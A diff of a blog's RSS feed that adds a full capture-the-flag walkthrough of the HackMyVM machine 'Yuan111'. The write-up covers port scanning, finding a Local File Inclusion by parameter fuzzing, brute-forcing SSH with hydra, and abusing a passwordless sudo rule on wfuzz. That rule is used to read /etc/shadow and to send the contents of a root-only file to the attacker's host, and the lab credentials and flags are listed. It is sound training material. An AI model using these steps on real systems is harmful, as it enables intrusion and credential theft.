@@ -1,40 +1,111 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Wfuzz on Null Blog</title>
     <link>https://nvru.github.io/tags/wfuzz/</link>
     <description>Recent content in Wfuzz on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/wfuzz/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/wfuzz/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Yuan111 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/yuan111/</link>
       <pubDate>Thu, 09 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/yuan111/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.19&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability, and escalate privileges by abusing a sudo misconfiguration allowing the execution of &lt;code&gt;wfuzz&lt;/code&gt; as root.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/yuan111/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.19 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.62 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;HTTP Title:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Rockyou.txt - 密码字典文件介绍
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Apache web server were exposed, so web enumeration was the obvious next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Yuan111 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.19</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability, and escalate privileges by abusing a sudo misconfiguration allowing the execution of <code>wfuzz</code> as root.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/yuan111/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.19 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.62 (Debian)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>HTTP Title:
+</span></span><span style="display:flex;"><span>Rockyou.txt - 密码字典文件介绍
+</span></span></code></pre></div><p>Only SSH and an Apache web server were exposed, so web enumeration was the obvious next step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing the web application revealed a simple page describing the famous <strong>rockyou.txt</strong> password wordlist. There was nothing interesting in the page itself or within the HTML source code.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hmv/yuan111/http.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the homepage did not reveal anything useful, I performed directory enumeration.</p>
+<p>During the scan, I discovered <code>file.php</code>.</p>
+<p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/yuan111/dir_brute.png"></p>
+<p>Accessing the file directly produced no output, suggesting it expected a parameter.</p>
+<p>To identify the parameter name, I fuzzed common parameter names while attempting to read <code>/etc/passwd</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -u <span style="color:#e6db74">&#34;http://10.10.10.19/file.php?FUZZ=/etc/passwd&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/burp-parameter-names.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-fs <span style="color:#ae81ff">0</span>
+</span></span></code></pre></div><p>The correct parameter was discovered to be:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>file
+</span></span></code></pre></div><hr>
+<h3 id="local-file-inclusion-lfi">Local File Inclusion (LFI)</h3>
+<p>Using the discovered parameter, I attempted to read <code>/etc/passwd</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://10.10.10.19/file.php?file=/etc/passwd
+</span></span></code></pre></div><p>The request successfully returned the contents of <code>/etc/passwd</code>, confirming a Local File Inclusion vulnerability.</p>
+<p><img alt="LFI" loading="lazy" src="/images/hmv/yuan111/lfi_passwd.png"></p>
+<p>From the output, only one regular user was present on the system:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tao
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Since the website revolved around <strong>rockyou.txt</strong>, I attempted to brute-force the SSH service using a reduced version of the RockYou wordlist.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l tao -P /opt/wordlists/rockyou-75.txt ssh://10.10.10.19 -v
+</span></span></code></pre></div><p>The attack quickly succeeded.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: tao
+</span></span><span style="display:flex;"><span>Password: rockyou
+</span></span></code></pre></div><p>Logging in via SSH confirmed valid credentials.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/yuan111/ssh_as_tao.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="tao--root">tao → root</h3>
+<p>The first thing I checked was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/yuan111/sudo_l.png"></p>
+<p>The user was allowed to execute the following binaries as any user, including root, without supplying a password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/wfuzz
+</span></span><span style="display:flex;"><span>/usr/bin/id
+</span></span></code></pre></div><p>There were no interesting SUID binaries, Linux capabilities, or other obvious privilege escalation vectors.</p>
+<p>While investigating the web application, I located the source code of <code>file.php</code>.</p>
+<p><img alt="file.php source" loading="lazy" src="/images/hmv/yuan111/filephp_src.png"></p>
+<p>The source code explained why the LFI only worked against <code>/etc/passwd</code>; additional filtering prevented access to other sensitive paths such as <code>/proc</code> or Tao&rsquo;s home directory.</p>
+<p>Since <code>wfuzz</code> could be executed as root, I attempted to leverage it to access files that normally require elevated privileges.</p>
+<p>One useful trick was using <code>/etc/shadow</code> as a wordlist.</p>
+<p><img alt="Shadow access" loading="lazy" src="/images/hmv/yuan111/shadow.png"></p>
+<p>Although this confirmed root-level file access, cracking the password was unsuccessful.</p>
+<p>Instead of focusing on password cracking, I used <code>wfuzz</code>&rsquo;s directory walking capabilities to enumerate files inside <code>/root</code>.</p>
+<p>One of the commands used was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/wfuzz -c <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-z file,/root/111.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--hc <span style="color:#ae81ff">404</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>http://10.10.10.2:8000/FUZZ
+</span></span></code></pre></div><p>The enumeration revealed the file containing the root password.</p>
+<p><img alt="Root password " loading="lazy" src="/images/hmv/yuan111/root_passwd.png"></p>
+<p><img alt="wfuzz enumeration" loading="lazy" src="/images/hmv/yuan111/list_wfuzz.png"></p>
+<p>Using the recovered password, I switched to the root account.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/yuan111/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tao:rockyou
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:q6I42RCMyMkDV45svyuF
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-21747e1ca09bfcc4f2551263db0f3dff}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-9bbd7af2a042a901b92dc203b3896621}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
